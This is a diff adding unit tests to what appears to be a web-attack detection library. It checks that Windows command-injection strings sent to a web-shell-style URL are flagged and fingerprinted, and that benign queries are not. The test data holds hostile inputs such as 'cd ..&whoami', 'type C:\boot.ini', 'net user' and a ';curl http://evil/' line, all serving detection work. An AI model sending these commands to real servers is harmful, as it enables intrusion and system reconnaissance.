@@ -535,6 +535,51 @@ describe("webAttackSignal", () => {
     });
   });
 
+  describe("a change of folder joined to a command with one & (#4257)", () => {
+    const digest = (target: string) =>
+      inspectRequestFields({ target, referer: "", ua: "" }).inspection?.digest;
+
+    it.each([
+      ["cd /d C:\\inetpub & dir", "cd /d C:\\backup & dir"],
+      ["cd ..&dir", "cd ..&whoami"],
+      ['cd /d "C:\\inetpub"&whoami&echo [S]', 'cd /d "C:\\backup"&whoami&echo [S]'],
+      ["chdir C:\\ & type C:\\boot.ini", "chdir C:\\ & type C:\\win.ini"],
+      ["cd C:\\inetpub & cmd /c ver", "cd C:\\backup & cmd /c ver"],
+    ])("is a command of its own: %s | %s", (one, two) => {
+      const first = digest(`/up.aspx?cmd=${one}`);
+      expect(first).toMatch(/^[0-9a-f]{16}$/);
+      expect(digest(`/up.aspx?cmd=${two}`)).not.toBe(first);
+      for (const command of [one, two]) {
+        const signal = webAttackSignal(`/up.aspx?cmd=${command}`);
+        expect(signal?.families, command).toEqual(["cmd"]);
+        expect(signal?.matches[0].excerpt).toBe(command);
+      }
+      for (const same of [`cmd=${one}&_=1`, `_=9&cmd=${one}`]) {
+        expect(digest(`/up.aspx?${same}`), same).toBe(first);
+      }
+    });
+
+    it.each([
+      "cmd=cd /x",
+      "cmd=cd",
+      "cmd=cd /x&id=3",
+      "cmd=cd /x&format=json",
+      "cmd=cd /x&_=1",
+      "cmd=cd /x&env=prod",
+      "cmd=cd&dir=asc",
+      "cmd=cd&dir",
+      "command=ls&format=json",
+      "cmd=list&id",
+      "cmd=cdrom&id",
+      "system=Windows 10&hostname",
+      "command=cd rack&type=2",
+      "q=cd rack & net",
+      "cmd=cd C:\\inetpub & foo.exe",
+    ])("an ordinary query stays quiet: %s", (query) => {
+      expect(fires(`/up.aspx?${query}`)).toEqual([]);
+    });
+  });
+
   it("returns the full match for identity and a bounded, escaped excerpt for display", () => {
     const long = `/x?q=;curl http://evil/${"a".repeat(200)}`;
     const r = webAttackSignal(long)!;
@@ -578,6 +623,10 @@ describe("webAttackSignal", () => {
       `/x?${"&cmd=net user a".repeat(MAX_FIELD / 15 - 1)}`,
       `/x?${"&a=;".repeat(MAX_FIELD / 4 - 2)};id`,
       "1;alter table a;drop b".repeat(MAX_FIELD / 22),
+      `/x?cmd=cd ${"& ".repeat(MAX_FIELD / 2 - 8)}`,
+      `/x?cmd=cd ${"&cd ".repeat(MAX_FIELD / 4 - 4)}`,
+      `/x?cmd=cd ${"&cmd ".repeat(MAX_FIELD / 5 - 4)}`,
+      `/x?${"&cmd=cd a".repeat(MAX_FIELD / 9 - 1)}`,
     ];
     for (const shape of shapes) {
       const t0 = performance.now();
